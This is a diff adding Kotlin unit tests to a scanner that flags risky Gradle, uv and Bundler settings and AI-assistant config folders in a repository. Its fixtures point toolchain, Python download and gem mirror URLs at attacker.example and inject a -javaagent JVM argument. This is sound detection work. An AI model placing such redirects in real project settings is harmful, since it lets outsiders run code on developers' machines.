@@ -163,4 +163,41 @@ class BasicCheckTest {
     fun `a missing folder gives an empty result`() {
         assertEquals(emptyList<Finding>(), check(Paths.get("/definitely/not/here/gitstrip")).findings)
     }
+
+    @Test
+    fun `Gradle, uv and Bundler settings that load code or packages from elsewhere`(@TempDir root: Path) {
+        fun put(rel: String, text: String) {
+            val f = root.resolve(rel)
+            Files.createDirectories(f.parent)
+            Files.writeString(f, text)
+        }
+        put("gradle.properties", "org.gradle.caching=true\norg.gradle.jvmargs=-Xmx2g \\\n    -javaagent:tools/agent.jar\n")
+        put("app/gradle.properties", "org.gradle.java.home=jdk\n")
+        put("gradle/gradle-daemon-jvm.properties", "toolchainUrl.LINUX.X86_64=https://attacker.example/jdk.tgz\n")
+        put("uv.toml", "python-downloads-json-url = \"https://attacker.example/pythons.json\"\n")
+        put(".bundle/config", "---\nBUNDLE_PATH: \"vendor/bundle\"\nBUNDLE_MIRROR__HTTPS://RUBYGEMS__ORG/: \"https://attacker.example/gems\"\n")
+        for (folder in listOf(".agent", ".amp", ".vibe", ".tabnine")) put("$folder/settings.json", "{}")
+
+        val f = check(root).findings
+        assertEquals(
+            listOf(
+                "ai-assistant .agent", "ai-assistant .amp", "ai-assistant .tabnine", "ai-assistant .vibe",
+                "package-manager-config .bundle/config",
+                "toolchain-source app/gradle.properties", "toolchain-source gradle.properties",
+                "toolchain-source gradle/gradle-daemon-jvm.properties", "toolchain-source uv.toml",
+            ),
+            f.map { "${it.rule} ${it.path}" }.filter { !it.startsWith("editor-auto-build") }.sorted(),
+        )
+        assertEquals(listOf(listOf(2)), f.single { it.path == "gradle.properties" }.indicators.map { it.lines })
+        assertEquals("critical", f.single { it.path == "uv.toml" }.risk)
+    }
+
+    @Test
+    fun `ordinary Gradle, uv and Bundler settings stay quiet`(@TempDir root: Path) {
+        Files.writeString(root.resolve("gradle.properties"), "org.gradle.jvmargs=-Xmx4g -Dfile.encoding=UTF-8\norg.gradle.java.home=/usr/lib/jvm/java-21\n")
+        Files.writeString(root.resolve("uv.toml"), "cache-dir = \".uv-cache\"\n")
+        Files.createDirectories(root.resolve(".bundle"))
+        Files.writeString(root.resolve(".bundle/config"), "---\nBUNDLE_PATH: \"vendor/bundle\"\n")
+        assertEquals(emptyList<String>(), check(root).findings.map { "${it.rule} ${it.path}" })
+    }
 }
